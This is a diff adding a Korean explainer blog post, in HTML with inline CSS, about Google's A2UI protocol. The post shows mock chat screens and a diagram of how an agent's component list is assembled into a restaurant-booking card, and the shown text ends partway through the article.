@@ -1,0 +1,685 @@
+---
+title: AI가 글 대신 예약 폼으로 답할 때, A2UI가 실어 나르는 것
+slug: a2ui-agent-to-user-interface
+excerpt: 요즘 AI는 긴 글 대신 버튼과 입력칸이 달린 카드로 답하기도 합니다. Google이 2026년 11월 1.0을 낸 A2UI로 에이전트가 화면 코드가 아니라 부품 목록을 보내는 이유, 그 목록이 앱마다 다른 모양으로 조립되는 과정, 버튼을 누르면 돌아가는 메시지, MCP Apps·AG-UI와의 관계를 실제 화면과 그림으로 봅니다.
+tags: [A2UI, Generative UI, AI Agent, MCP Apps, AG-UI, Google]
+category: ai
+cover_image: https://wzaqtubtqwpddouevwbk.supabase.co/storage/v1/object/public/post-images/thumbs/a2ui-agent-to-user-interface-mx3fh48p.jpg
+---
+<!-- page -->
+<!-- layout: 분할 없는 히어로(채팅 창 두 장 펼쳐 놓기 + 아래 뒷단 띠) → 쪽지|카드 전폭 그림 → 코드냐 목록이냐 두 장 → 글|공식 그림 2단 → 네 단계 화면 전폭 → 생명선 실험판 띠 → 실제 서비스 벤토 → 편지와 길 두 줄 → 연표 띠 → 제목|글 참고 자료 | 글의 성격: 겉(카드로 답하는 채팅) → 뒷단(부품 목록·조립·메시지) → 이웃 기술·최근 발표 순으로 내려가는 단일 주제 글, 공식 이미지를 많이 인용 | 버린 후보: 그림 고정 스크롤리텔링(네 단계는 화면 네 장을 나란히 두는 편이 비교가 쉽다), 슬라이더(바꿔 볼 연속 값이 없다) -->
+<style>
+.post-page .au {
+  --au-red: rgb(204, 52, 40); --au-ok: rgb(14, 128, 98); --au-a: rgb(37, 99, 235);
+  --au-ink: color-mix(in srgb, var(--fg-strong) 62%, var(--bg-base));
+  --au-line: color-mix(in srgb, var(--fg-strong) 40%, var(--bg-base));
+  color: var(--fg-normal); font-family: var(--font-sans); word-break: keep-all;
+}
+[data-theme="dark"] .post-page .au-btn { color: #0b1530; }
+[data-theme="dark"] .post-page .au { --au-red: rgb(255, 120, 104); --au-ok: rgb(80, 205, 160); --au-a: rgb(120, 170, 255); }
+.post-page .au * { box-sizing: border-box; }
+.post-page .au-wrap { max-width: 1160px; margin: 0 auto; padding: 0 40px; }
+.post-page .au h1, .post-page .au h2, .post-page .au h3 { font-family: var(--font-display); color: var(--fg-strong); letter-spacing: -0.02em; margin: 0; word-break: keep-all; }
+.post-page .au h1 { font-size: clamp(32px, 5vw, 54px); line-height: 1.26; margin-bottom: 28px; max-width: 920px; }
+.post-page .au h2 { font-size: clamp(24px, 3.1vw, 34px); line-height: 1.38; margin-bottom: 24px; }
+.post-page .au h3 { font-size: 18px; line-height: 1.5; margin-bottom: 10px; }
+.post-page .au p { font-size: 17px; line-height: 1.85; margin: 0 0 1.4em; }
+.post-page .au b { color: var(--fg-strong); }
+.post-page .au a { color: var(--fg-strong); text-underline-offset: 3px; }
+.post-page .au code { font-family: var(--font-mono); font-size: 0.86em; background: var(--bg-muted); padding: 1px 6px; border-radius: var(--radius-xs); }
+.post-page .au pre code { background: none; padding: 0; }
+.post-page .au figure { margin: 0; min-width: 0; }
+.post-page .au img { display: block; width: 100%; height: auto; border-radius: 10px; border: 1px solid var(--line-subtle); }
+[data-theme="dark"] .post-page .au img { filter: brightness(.9); }
+.post-page .au p.au-cap, .post-page .au .au-cap { font-size: 15px; color: var(--fg-neutral); margin: 14px 0 0; line-height: 1.7; }
+.post-page .au-sec { padding: clamp(100px, 11vw, 150px) 0 0; }
+.post-page .au-text > p, .post-page .au-text > details { max-width: 720px; }
+.post-page .au-text > p:last-child { margin-bottom: 0; }
+.post-page .au .au-wide { margin-top: clamp(36px, 4vw, 56px); }
+.post-page .au-after { margin-top: clamp(32px, 4vw, 48px); }
+.post-page .au-row { display: grid; grid-template-columns: minmax(0, 5fr) minmax(0, 6fr); gap: clamp(32px, 5vw, 72px); align-items: start; }
+.post-page .au-row.rev { grid-template-columns: minmax(0, 6fr) minmax(0, 5fr); }
+.post-page .au-pen { font-family: var(--font-sans); color: var(--au-red); font-size: 15.5px; line-height: 1.45; font-weight: 600; font-style: normal; }
+.post-page .au-hero { padding: clamp(56px, 9vw, 104px) 0 0; }
+.post-page .au-eyebrow { font-family: var(--font-mono); font-size: 13px; letter-spacing: .08em; color: var(--fg-alternative); text-transform: uppercase; margin-bottom: 18px; }
+.post-page .au-lede { font-size: 18px !important; max-width: 760px; }
+.post-page .au details { margin: 8px 0 0; }
+.post-page .au details summary { cursor: pointer; font-weight: 600; color: var(--fg-strong); font-size: 16px; padding: 6px 0; }
+.post-page .au details > *:not(summary) { margin-top: 14px; }
+.post-page .au-band { background: var(--bg-subtle); margin-top: clamp(36px, 4vw, 56px); padding: clamp(36px, 5vw, 60px) 0; }
+
+/* 채팅 창 */
+.post-page .au-spread { display: grid; gap: clamp(20px, 3vw, 36px); grid-template-columns: repeat(2, minmax(0, 1fr)); align-items: stretch; }
+.post-page .au-fh { font-size: 16px !important; font-weight: 700; color: var(--fg-strong); margin: 0 0 12px !important; line-height: 1.5 !important; }
+.post-page .au-spread > div, .post-page .au-vs > div { display: flex; flex-direction: column; min-width: 0; }
+.post-page .au-chat { flex: 1; display: flex; flex-direction: column; min-width: 0; background: var(--bg-base); border: 1px solid var(--line-subtle); border-radius: 18px; overflow: hidden; box-shadow: 0 10px 30px -18px rgba(20, 30, 50, 0.28); }
+.post-page .au-bar { display: flex; align-items: center; justify-content: space-between; gap: 8px; padding: 12px 16px; border-bottom: 1px solid var(--line-subtle); font-size: 14px; font-weight: 600; color: var(--fg-strong); }
+.post-page .au-bar small { font-size: 12.5px; font-weight: 400; color: var(--fg-neutral); }
+.post-page .au-log { flex: 1; display: flex; flex-direction: column; gap: 16px; padding: 20px 16px 22px; }
+.post-page .au-me { align-self: flex-end; max-width: 82%; background: var(--bg-muted); border-radius: 18px; padding: 8px 15px; font-size: 15px; color: var(--fg-strong); line-height: 1.5; }
+.post-page .au-ai { display: grid; grid-template-columns: 28px minmax(0, 1fr); gap: 10px; font-size: 15px; line-height: 1.65; color: var(--fg-strong); }
+.post-page .au-ai .av { width: 28px; height: 28px; border-radius: 50%; border: 1px solid var(--line-subtle); display: grid; place-items: center; color: var(--fg-neutral); }
+.post-page .au svg.ic { display: block; fill: none; stroke: currentColor; stroke-width: 1.7; stroke-linecap: round; stroke-linejoin: round; }
+.post-page .au-ai ol { margin: 6px 0 0; padding-left: 20px; font-size: 14.5px; }
+.post-page .au-ai ol li { margin: 0 0 2px; line-height: 1.6; }
+.post-page .au-ai .acts { display: flex; gap: 12px; margin-top: 8px; color: var(--fg-neutral); }
+.post-page .au-box { display: flex; align-items: center; gap: 10px; margin: 0 12px 12px; padding: 8px 8px 8px 14px; border: 1px solid var(--line-subtle); border-radius: 24px; color: var(--fg-neutral); font-size: 14.5px; }
+.post-page .au-box span { flex: 1; min-width: 0; }
+.post-page .au-box .send { width: 30px; height: 30px; border-radius: 50%; display: grid; place-items: center; background: var(--fg-strong); color: var(--bg-base); }
+.post-page .au-more { font-size: 13.5px; color: var(--fg-neutral); text-align: center; }
+
+/* 앱 부품으로 그린 카드 */
+.post-page .au-card { border: 1px solid var(--line-subtle); border-radius: 16px; padding: 14px; background: var(--bg-base); display: grid; gap: 10px; max-width: 340px; }
+.post-page .au-card img { border-radius: 10px; aspect-ratio: 16 / 9; object-fit: cover; border: 0; }
+.post-page .au-card .t { font-weight: 700; font-size: 16px; color: var(--fg-strong); }
+.post-page .au-card .s { font-size: 13.5px; color: var(--fg-neutral); margin-top: -6px; }
+.post-page .au-fld { display: flex; justify-content: space-between; align-items: center; border: 1px solid var(--line-subtle); border-radius: 10px; padding: 7px 12px; font-size: 14px; color: var(--fg-strong); }
+.post-page .au-fld small { color: var(--fg-neutral); font-size: 12.5px; }
+.post-page .au-btn { border-radius: 10px; background: var(--au-a); color: #fff; text-align: center; padding: 9px; font-weight: 700; font-size: 14.5px; }
+.post-page .au-wire { margin-top: 28px; display: flex; flex-wrap: wrap; gap: 8px; align-items: center; font-size: 14px; }
+.post-page .au-wire .k { font-size: 15px; font-weight: 700; color: var(--fg-strong); margin-right: 4px; }
+.post-page .au-chip { display: inline-block; border: 1px solid var(--au-line); border-radius: 999px; padding: 3px 11px; font-size: 13.5px; color: var(--fg-strong); background: var(--bg-base); white-space: nowrap; }
+
+/* 쪽지 → 조립 */
+.post-page .au-asm { display: grid; grid-template-columns: minmax(0, 1fr) 56px minmax(0, 1fr); gap: 20px; align-items: center; }
+.post-page .au-slips { display: grid; gap: 9px; }
+.post-page .au-slip { display: grid; grid-template-columns: 26px minmax(0, 1fr); gap: 10px; align-items: start; border: 1px dashed var(--au-line); border-radius: 8px; padding: 8px 12px; background: var(--bg-base); font-size: 14.5px; line-height: 1.5; }
+.post-page .au-slip:nth-child(odd) { transform: rotate(-.5deg); }
+.post-page .au-slip:nth-child(3n) { transform: rotate(.5deg); }
+.post-page .au-slip .id { font-family: var(--font-mono); font-weight: 700; color: var(--fg-strong); }
+.post-page .au-slip .in { display: block; font-size: 13.5px; color: var(--fg-neutral); }
+.post-page .au-slip.root { border-style: solid; border-color: var(--fg-strong); }
+.post-page .au-n { width: 24px; height: 24px; border-radius: 50%; background: var(--fg-strong); color: var(--bg-base); font-size: 12.5px; font-weight: 700; display: inline-grid; place-items: center; flex: none; }
+.post-page .au-arrow { display: grid; place-items: center; color: var(--fg-neutral); }
+.post-page .au-built { position: relative; display: grid; gap: 12px; justify-items: start; }
+.post-page .au-built .au-card { position: relative; width: 100%; max-width: 380px; }
+.post-page .au-tag { position: absolute; right: -12px; }
+.post-page .au-built .au-card > * { position: relative; }
+.post-page .au-built .lbl { position: absolute; top: -10px; left: -12px; }
+
+/* 코드냐 목록이냐 */
+.post-page .au-vs { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: clamp(24px, 4vw, 56px); }
+.post-page .au-code { background: var(--code-bg, #282c34); color: var(--code-fg, #abb2bf); border-radius: 12px; padding: 16px 18px; font-family: var(--font-mono); font-size: 13.5px; line-height: 1.75; overflow: hidden; }
+.post-page .au-code div { white-space: pre-wrap; word-break: break-all; }
+.post-page .au-code .bad { text-decoration: underline wavy rgb(255, 110, 95); text-underline-offset: 4px; color: #ffb4a8; }
+.post-page .au-shelf { border: 1px solid var(--line-subtle); border-radius: 12px; padding: 14px; display: flex; flex-wrap: wrap; gap: 6px; }
+.post-page .au-shelf .au-chip { font-size: 12.5px; padding: 2px 9px; }
+.post-page .au-gate { display: grid; gap: 8px; margin-top: 14px; }
+.post-page .au-gate div { display: flex; align-items: center; gap: 10px; font-size: 14.5px; }
+.post-page .au-gate .ok { color: var(--au-ok); font-weight: 700; }
+.post-page .au-gate .no { color: var(--au-red); font-weight: 700; }
+.post-page .au-gate .x .au-chip { text-decoration: line-through; border-color: var(--au-red); color: var(--au-red); }
+
+/* 네 단계 */
+.post-page .au-four { display: grid; grid-template-columns: repeat(4, minmax(0, 1fr)); gap: clamp(14px, 2vw, 26px); }
+.post-page .au-phone { border: 1.5px solid var(--au-line); border-radius: 22px; padding: 14px 12px; aspect-ratio: 9 / 12.5; display: grid; align-content: start; gap: 8px; background: var(--bg-base); position: relative; }
+.post-page .au-phone .ph { border-radius: 8px; background: var(--bg-muted); }
+.post-page .au-phone .ph.l { height: 14px; width: 70%; }
+.post-page .au-phone .ph.img { aspect-ratio: 16 / 9; }
+.post-page .au-phone .ph.f { height: 28px; }
+.post-page .au-phone .ph.b { height: 30px; background: color-mix(in srgb, var(--au-a) 30%, var(--bg-muted)); }
+.post-page .au-phone .frame { position: absolute; inset: 12px; border: 1.5px dashed var(--au-line); border-radius: 14px; }
+.post-page .au-phone img { border: 0; border-radius: 8px; aspect-ratio: 16 / 9; object-fit: cover; }
+.post-page .au-phone .ps { font-size: 12.5px; color: var(--fg-neutral); border-radius: 4px; }
+.post-page .au-phone .tt { font-weight: 700; font-size: 14px; color: var(--fg-strong); line-height: 1.4; }
+.post-page .au-phone .au-fld { font-size: 12.5px; padding: 5px 9px; }
+.post-page .au-phone .au-btn { font-size: 12.5px; padding: 6px; }
+.post-page .au-phone .hot { outline: 2.5px solid var(--au-red); outline-offset: 2px; }
+.post-page .au-step { margin-top: 12px; font-size: 14.5px; line-height: 1.55; }
+.post-page .au-step b { display: block; font-size: 15.5px; }
+.post-page .au-step code { font-size: 12.5px; }
+
+/* 생명선 */
+.post-page .au-life { position: relative; display: grid; grid-template-columns: repeat(3, minmax(0, 1fr)); row-gap: 6px; }
+.post-page .au-life .hd { text-align: center; font-weight: 700; color: var(--fg-strong); font-size: 15.5px; padding-bottom: 10px; display: grid; justify-items: center; gap: 6px; }
+.post-page .au-life .hd span { width: 40px; height: 40px; border-radius: 50%; border: 1.5px solid var(--au-line); display: grid; place-items: center; background: var(--bg-base); }
+.post-page .au-life::before, .post-page .au-life::after { content: ""; position: absolute; top: 64px; bottom: 0; width: 0; border-left: 1.5px dashed var(--au-line); }
+.post-page .au-life::before { left: calc(100% / 6); }
+.post-page .au-life::after { left: calc(100% * 5 / 6); }
+.post-page .au-life .mid { position: absolute; top: 64px; bottom: 0; left: 50%; border-left: 1.5px dashed var(--au-line); }
+.post-page .au-msg { position: relative; z-index: 1; padding: 6px 0 12px; }
+.post-page .au-msg .ln { position: relative; height: 2px; background: var(--fg-strong); margin: 0 calc(50% / 3 * 0); }
+.post-page .au-msg .ln::after { content: ""; position: absolute; top: -5px; width: 10px; height: 10px; border-top: 2px solid var(--fg-strong); border-right: 2px solid var(--fg-strong); }
+.post-page .au-msg.r .ln::after { right: 0; transform: rotate(45deg); }
+.post-page .au-msg.l .ln::after { left: 0; transform: rotate(-135deg); }
+.post-page .au-msg.dash .ln { background: none; border-top: 2px dashed var(--fg-neutral); height: 0; }
+.post-page .au-msg.dash .ln::after { border-color: var(--fg-neutral); top: -6px; }
+.post-page .au-msg.self .ln { display: none; }
+.post-page .au-msg .tx { font-size: 14.5px; line-height: 1.5; margin-bottom: 8px; color: var(--fg-strong); background: var(--bg-subtle); padding: 0 8px; display: flex; gap: 8px; align-items: flex-start; }
+.post-page .au-msg .tx code { font-size: 12.5px; }
+.post-page .au-msg .tx small { display: block; color: var(--fg-neutral); font-size: 13px; }
+.post-page .au-msg .au-pen { display: block; font-size: 14px; }
+.post-page .au-msg.c12 { grid-column: 1 / 3; }
+.post-page .au-msg.c23 { grid-column: 2 / 4; }
+.post-page .au-msg.c12 .ln, .post-page .au-msg.c23 .ln { margin: 0 25%; }
+.post-page .au-msg.c12 .tx, .post-page .au-msg.c23 .tx { margin-left: 25%; margin-right: 25%; }
+.post-page .au-msg.c1 { grid-column: 1 / 2; padding-left: calc(50% + 12px); }
+
+/* 실제 서비스 */
+.post-page .au-bento { display: grid; grid-template-columns: minmax(0, 4fr) minmax(0, 7fr); gap: clamp(20px, 3vw, 36px); align-items: start; }
+.post-page .au-bento .col { display: grid; gap: clamp(28px, 3vw, 40px); }
+
+/* 편지와 길 */
+.post-page .au-lane { display: grid; grid-template-columns: 150px minmax(0, 1fr) 40px minmax(0, 1.2fr) 40px minmax(0, 1fr); align-items: center; gap: 12px; padding: 22px 0; border-top: 1px solid var(--line-subtle); }
+.post-page .au-lane:last-of-type { border-bottom: 1px solid var(--line-subtle); }
+.post-page .au-lane .nm { font-weight: 700; color: var(--fg-strong); font-size: 16px; line-height: 1.4; }
+.post-page .au-lane .nm small { display: block; font-weight: 400; color: var(--fg-neutral); font-size: 13px; }
+.post-page .au-lane .who { font-size: 14.5px; text-align: center; color: var(--fg-strong); }
+.post-page .au-lane .to { color: var(--fg-neutral); display: grid; place-items: center; }
+.post-page .au-frame { border: 6px solid color-mix(in srgb, var(--fg-strong) 22%, var(--bg-base)); border-radius: 8px; padding: 10px; font-family: var(--font-mono); font-size: 12px; line-height: 1.6; color: var(--fg-strong); background: var(--bg-base); }
+.post-page .au-note { border: 1px dashed var(--au-line); border-radius: 6px; padding: 8px 10px; font-family: var(--font-mono); font-size: 12px; line-height: 1.6; color: var(--fg-strong); background: var(--bg-base); transform: rotate(-1deg); }
+.post-page .au-app { border: 1px solid var(--line-subtle); border-radius: 12px; padding: 10px; display: grid; gap: 6px; font-size: 12.5px; background: var(--bg-base); }
+.post-page .au-app .ifr { border: 6px solid color-mix(in srgb, var(--fg-strong) 22%, var(--bg-base)); border-radius: 6px; padding: 6px; font-family: Georgia, serif; font-size: 12.5px; background: color-mix(in srgb, #f3d27a 30%, var(--bg-base)); color: var(--fg-strong); }
+.post-page .au-road { margin-top: 20px; display: flex; flex-wrap: wrap; align-items: center; gap: 8px; font-size: 14.5px; }
+.post-page .au-road .k { font-weight: 700; color: var(--fg-strong); margin-right: 6px; }
+
+/* 격리된 칸 + 길 */
+.post-page .au-ifr { position: relative; border: 6px solid color-mix(in srgb, var(--fg-strong) 18%, var(--bg-base)); border-radius: 4px; background: #fff7df; color: #3b2f12; font-family: Georgia, "Times New Roman", serif; overflow: hidden; }
+.post-page .au-ifr .hd { display: flex; justify-content: space-between; background: #7a2a12; color: #fff; padding: 6px 10px; font-size: 14px; letter-spacing: .02em; }
+.post-page .au-ifr .bd { display: grid; gap: 8px; padding: 12px 22px 14px 12px; font-size: 13.5px; }
+.post-page .au-ifr .bd i { justify-self: start; font-style: normal; background: #e0a100; color: #3b2f12; padding: 4px 12px; font-size: 12.5px; letter-spacing: .08em; }
+.post-page .au-ifr .sb { position: absolute; right: 2px; top: 34px; bottom: 6px; width: 8px; border-radius: 4px; background: #d7c79b; }
+.post-page .au-lanes { display: block; width: 100%; max-width: 860px; height: auto; color: var(--fg-strong); }
+.post-page .au-lanes.narrow { display: none; max-width: 360px; }
+.post-page .au-lanes text { font-family: var(--font-sans); font-size: 16px; fill: var(--fg-strong); }
+.post-page .au-lanes .sm { font-size: 12px; }
+.post-page .au-lanes .sub { font-weight: 400; font-size: 14px; fill: var(--fg-neutral); }
+.post-page .au-lanes .lb text { font-weight: 700; paint-order: stroke; stroke: var(--bg-base); stroke-width: 8px; stroke-linejoin: round; }
+.post-page .au-lanes .nd circle, .post-page .au-lanes .nd rect { fill: var(--bg-base); stroke: var(--au-line); stroke-width: 1.5; }
+.post-page .au-lanes .ln path { fill: none; stroke: var(--fg-strong); stroke-width: 2; }
+.post-page .au-lanes .slip rect { fill: var(--bg-base); stroke: var(--au-line); stroke-width: 1.5; stroke-dasharray: 4 3; }
+.post-page .au-lanes .slip text { font-size: 14px; }
+.post-page .au-lanes .pen { fill: var(--au-red); font-weight: 600; font-size: 15px; }
+@media (max-width: 640px) { .post-page .au-lanes.wide { display: none; } .post-page .au-lanes.narrow { display: block; margin: 0 auto; } }
+
+/* 연표 */
+.post-page .au-tl { position: relative; display: grid; grid-template-columns: repeat(6, minmax(0, 1fr)); gap: 14px; padding-top: 30px; }
+.post-page .au-tl::before { content: ""; position: absolute; left: 0; right: 0; top: 10px; height: 2px; background: var(--au-line); }
+.post-page .au-tl > div { position: relative; font-size: 14px; line-height: 1.55; }
+.post-page .au-tl > div::before { content: ""; position: absolute; top: -26px; left: 0; width: 12px; height: 12px; border-radius: 50%; background: var(--bg-base); border: 2px solid var(--fg-strong); }
+.post-page .au-tl > div.now::before { background: var(--au-red); border-color: var(--au-red); width: 16px; height: 16px; top: -28px; }
+.post-page .au-tl .d { font-family: var(--font-mono); font-size: 13px; color: var(--fg-neutral); display: block; }
+.post-page .au-tl b { display: block; font-size: 15.5px; margin: 2px 0 4px; }
+.post-page .au-tl .now b { color: var(--au-red); }
+.post-page .au-map { width: 100%; border-collapse: collapse; font-size: 15px; }
+.post-page .au-map td, .post-page .au-map th { border-bottom: 1px solid var(--line-subtle); padding: 8px 10px; text-align: left; }
+.post-page .au-map td:first-child { color: var(--fg-neutral); text-decoration: line-through; }
+
+.post-page .au-refs { display: grid; grid-template-columns: minmax(0, 4fr) minmax(0, 8fr); gap: clamp(24px, 4vw, 64px); }
+.post-page .au-refs ul { margin: 0; padding-left: 20px; }
+.post-page .au-refs li { font-size: 15.5px; line-height: 1.7; margin-bottom: 8px; }
+.post-page .au-end { padding-bottom: 120px; }
+
+@media (max-width: 900px) {
+  .post-page .au-four { grid-template-columns: repeat(2, minmax(0, 1fr)); row-gap: 32px; }
+  .post-page .au-tl { grid-template-columns: 1fr; padding: 0 0 0 30px; gap: 22px; }
+  .post-page .au-tl::before { left: 6px; right: auto; top: 0; bottom: 0; width: 2px; height: auto; }
+  .post-page .au-tl > div::before { top: 4px; left: -30px; }
+  .post-page .au-tl > div.now::before { top: 2px; left: -32px; }
+  .post-page .au-lane { grid-template-columns: 1fr; gap: 10px; }
+  .post-page .au-lane .to { transform: rotate(90deg); }
+}
+@media (max-width: 760px) {
+  .post-page .au-wrap { padding: 0 20px; }
+  .post-page .au-spread, .post-page .au-row, .post-page .au-row.rev, .post-page .au-vs, .post-page .au-bento, .post-page .au-refs { grid-template-columns: minmax(0, 1fr); }
+  .post-page .au-asm { grid-template-columns: minmax(0, 1fr); }
+  .post-page .au-arrow { transform: rotate(90deg); }
+  .post-page .au-built { padding-left: 14px; padding-top: 10px; }
+  .post-page .au-life .hd { font-size: 14px; }
+  .post-page .au-msg .tx { font-size: 13.5px; }
+  .post-page .au-msg.c12 .tx, .post-page .au-msg.c23 .tx { margin: 0 0 8px; padding: 4px 8px; border-radius: 6px; background: var(--bg-base); }
+  .post-page .au-spread { row-gap: 44px; }
+}
+@media (max-width: 480px) {
+  .post-page .au-four { gap: 14px; row-gap: 28px; }
+  .post-page .au-phone { padding: 10px 8px; gap: 6px; border-radius: 16px; aspect-ratio: 9 / 16; }
+  .post-page .au-phone .ps { font-size: 12.5px; color: var(--fg-neutral); border-radius: 4px; }
+.post-page .au-phone .tt { font-size: 12.5px; }
+  .post-page .au-phone .au-fld, .post-page .au-phone .au-btn { font-size: 11px; padding: 4px 6px; }
+  .post-page .au-phone .frame { inset: 8px; }
+  .post-page .au-step { font-size: 14px; }
+}
+</style>
+<div class="au">
+  <header class="au-hero">
+    <div class="au-wrap">
+      <p class="au-eyebrow">A2UI · Agent-to-User Interface</p>
+      <h1>AI가 글 대신 예약 폼으로 답할 때, A2UI가 실어 나르는 것</h1>
+      <p class="au-lede">AI 채팅에 식당 예약을 부탁하면 보통 긴 목록이 돌아오고 그 뒤로 "몇 시요? 몇 명이요?"가 몇 번 오갑니다. 요즘은 버튼과 입력칸이 달린 카드가 바로 뜨기도 합니다. 그 카드를 그린 것은 AI일까요, 앱일까요? 뒷단으로 내려가 Google이 2026년 11월 11일 1.0을 낸 A2UI가 무엇을 주고받는지 봅니다.</p>
+      <figure class="au-wide" data-figure>
+        <div class="au-spread" data-thumb>
+          <div>
+            <p class="au-fh">글로만 답하는 AI</p>
+            <div class="au-chat">
+              <div class="au-bar"><span>새 채팅</span><small>예시 화면</small></div>
+              <div class="au-log">
+                <div class="au-me">토요일 저녁에 4명 식당 예약해 줘</div>
+                <div class="au-ai"><div class="av" aria-hidden="true"><svg class="ic" width="16" height="16" viewBox="0 0 24 24"><path d="M12 3l1.9 5.6L19.5 10.5l-5.6 1.9L12 18l-1.9-5.6L4.5 10.5l5.6-1.9z"/></svg></div><div>토요일 저녁에 4명이 갈 수 있는 곳입니다.<ol><li>골목 사천요리 · 18:00, 19:30 가능</li><li>한옥 국숫집 · 19:00 가능</li><li>바다 횟집 · 20:00 가능</li></ol>어느 곳, 몇 시로 할까요?</div></div>
+                <div class="au-me">1번, 7시 반</div>
+                <div class="au-ai"><div class="av" aria-hidden="true"><svg class="ic" width="16" height="16" viewBox="0 0 24 24"><path d="M12 3l1.9 5.6L19.5 10.5l-5.6 1.9L12 18l-1.9-5.6L4.5 10.5l5.6-1.9z"/></svg></div><div>인원은 4명이 맞나요? 예약자 이름도 알려 주세요.<em class="au-pen" style="display:block;margin-top:6px">묻고 답하기가 계속 이어진다</em></div></div>
+              </div>
+              <div class="au-box" aria-hidden="true"><svg class="ic" width="18" height="18" viewBox="0 0 24 24"><path d="M12 5v14M5 12h14"/></svg><span>무엇이든 물어보세요</span><i class="send"><svg class="ic" width="16" height="16" viewBox="0 0 24 24"><path d="M12 19V5M6 11l6-6 6 6"/></svg></i></div>
+            </div>
+          </div>
+          <div>
+            <p class="au-fh">카드로 답하는 AI</p>
+            <div class="au-chat">
+              <div class="au-bar"><span>새 채팅</span><small>예시 화면</small></div>
+              <div class="au-log">
+                <div class="au-me">토요일 저녁에 4명 식당 예약해 줘</div>
+                <div class="au-ai"><div class="av" aria-hidden="true"><svg class="ic" width="16" height="16" viewBox="0 0 24 24"><path d="M12 3l1.9 5.6L19.5 10.5l-5.6 1.9L12 18l-1.9-5.6L4.5 10.5l5.6-1.9z"/></svg></div><div>
+                  <div class="au-card">
+                    <img src="/post-assets/a2ui-agent-to-user-interface/dish.webp" alt="그릇에 담긴 마파두부 사진" loading="lazy">
+                    <div class="t">골목 사천요리</div><div class="s">토요일 저녁 · 4인석 있음</div>
+                    <div class="au-fld"><span>11월 28일 토 · 19:30</span><small>날짜 고르기</small></div>
+                    <div class="au-fld"><span>4명</span><small>인원</small></div>
+                    <div class="au-btn">예약하기</div>
+                  </div>
+                  <em class="au-pen" style="display:block;margin-top:8px">앱이 자기 부품으로 그린 카드</em>
+                </div></div>
+              </div>
+              <div class="au-box" aria-hidden="true"><svg class="ic" width="18" height="18" viewBox="0 0 24 24"><path d="M12 5v14M5 12h14"/></svg><span>무엇이든 물어보세요</span><i class="send"><svg class="ic" width="16" height="16" viewBox="0 0 24 24"><path d="M12 19V5M6 11l6-6 6 6"/></svg></i></div>
+            </div>
+          </div>
+        </div>
+        <div class="au-wire">
+          <span class="k">뒷단: 앱이 받은 것</span>
+          <span class="au-chip">카드</span><span class="au-chip">사진</span><span class="au-chip">글자 "골목 사천요리"</span><span class="au-chip">날짜 고르기</span><span class="au-chip">입력칸 "인원"</span><span class="au-chip">버튼 "예약하기"</span>
+          <em class="au-pen">그림도 화면 코드도 아니고, 부품 이름과 값뿐</em>
+        </div>
+        <p class="au-cap">실제 서비스를 캡처한 화면이 아니라 본떠 그린 예시이고, 식당과 시간도 지어낸 값입니다. 음식 사진: Google Developers Blog, <a href="https://developers.googleblog.com/introducing-a2ui-an-open-project-for-agent-driven-interfaces/">Introducing A2UI</a>(2025-12-15)의 예약 화면에서 잘라 씀.</p>
+      </figure>
+    </div>
+  </header>
+
+  <section class="au-sec">
+    <div class="au-wrap">
+      <div class="au-text">
+        <h2>에이전트는 화면 대신 무엇을 보낼까요?</h2>
+        <p>부품 목록을 보냅니다. 에이전트(agent)는 사용자 요청을 받아 스스로 도구를 쓰며 일을 처리하는 AI 프로그램입니다. A2UI(Agent-to-User Interface)는 이 에이전트가 "어떤 부품을 어떻게 놓을지"를 데이터로 적어 앱에 보내는 약속입니다. 부품마다 이름표가 붙어 있고, 상자처럼 다른 부품을 품는 부품은 "내 안에 누가 들어가는지"를 이름표로 적습니다.</p>
+        <p>조립 쪽지 묶음이라고 생각하면 쉽습니다. 부품은 이미 앱의 상자 안에 있고, 에이전트는 "어느 부품을 어디에" 적은 쪽지만 보냅니다. 다만 같은 쪽지라도 앱마다 부품 생김새가 달라서 결과 모양은 앱이 정합니다.</p>
+      </div>
+      <figure class="au-wide" data-figure>
+        <div class="au-asm">
+          <div class="au-slips" aria-label="순서가 섞인 부품 쪽지 여덟 장">
+            <div class="au-slip"><span class="au-n">7</span><div><span class="id">book</span> 버튼<span class="in">안에: book_label · 누르면 "reserve"</span></div></div>
+            <div class="au-slip"><span class="au-n">3</span><div><span class="id">title</span> 글자<span class="in">값: 데이터의 /place/name</span></div></div>
+            <div class="au-slip root"><span class="au-n">1</span><div><span class="id">root</span> 카드<span class="in">안에: body — 조립은 여기서 시작</span></div></div>
+            <div class="au-slip"><span class="au-n">5</span><div><span class="id">when</span> 날짜 고르기<span class="in">값: /form/time</span></div></div>
+            <div class="au-slip"><span class="au-n">2</span><div><span class="id">body</span> 세로 줄<span class="in">안에: photo, title, when, size, book</span></div></div>
+            <div class="au-slip"><span class="au-n">4</span><div><span class="id">photo</span> 사진<span class="in">값: /place/photo</span></div></div>
+            <div class="au-slip"><span class="au-n">6</span><div><span class="id">size</span> 입력칸 "인원"<span class="in">값: /form/size</span></div></div>
+            <div class="au-slip"><span class="au-n">8</span><div><span class="id">book_label</span> 글자 "예약하기"</div></div>
+          </div>
+          <div class="au-arrow" aria-hidden="true"><svg class="ic" width="40" height="24" viewBox="0 0 40 24"><path d="M2 12h34M28 5l8 7-8 7"/></svg></div>
+          <div class="au-built">
+            <div class="au-card" style="outline:1.5px solid var(--fg-strong);outline-offset:8px">
+              <span class="au-n" style="position:absolute;top:-22px;left:-22px">1</span>
+              <div style="display:grid;gap:10px;outline:1.5px dashed var(--au-line);outline-offset:4px;border-radius:6px;position:relative">
+                <span class="au-n" style="position:absolute;top:-14px;right:-14px;z-index:2">2</span>
+                <div style="position:relative"><img src="/post-assets/a2ui-agent-to-user-interface/dish.webp" alt="" loading="lazy"><span class="au-n" style="position:absolute;top:6px;left:6px">4</span></div>
+                <div class="t" style="display:flex;gap:8px;align-items:center"><span class="au-n">3</span>골목 사천요리</div>
+                <div class="au-fld"><span style="display:flex;gap:8px;align-items:center"><span class="au-n">5</span>11월 28일 토 · 19:30</span></div>
+                <div class="au-fld"><span style="display:flex;gap:8px;align-items:center"><span class="au-n">6</span>4명</span><small>인원</small></div>
+                <div class="au-btn" style="display:flex;justify-content:center;gap:8px;align-items:center"><span class="au-n" style="background:#fff;color:var(--au-a)">7</span>예약하기 <span class="au-n" style="background:#fff;color:var(--au-a)">8</span></div>
+              </div>
+            </div>
+          </div>
+        </div>
+        <p class="au-pen" style="margin:22px 0 4px">쪽지 순서는 뒤죽박죽이어도 1번(root)부터 "안에:"를 따라가면 카드가 선다</p>
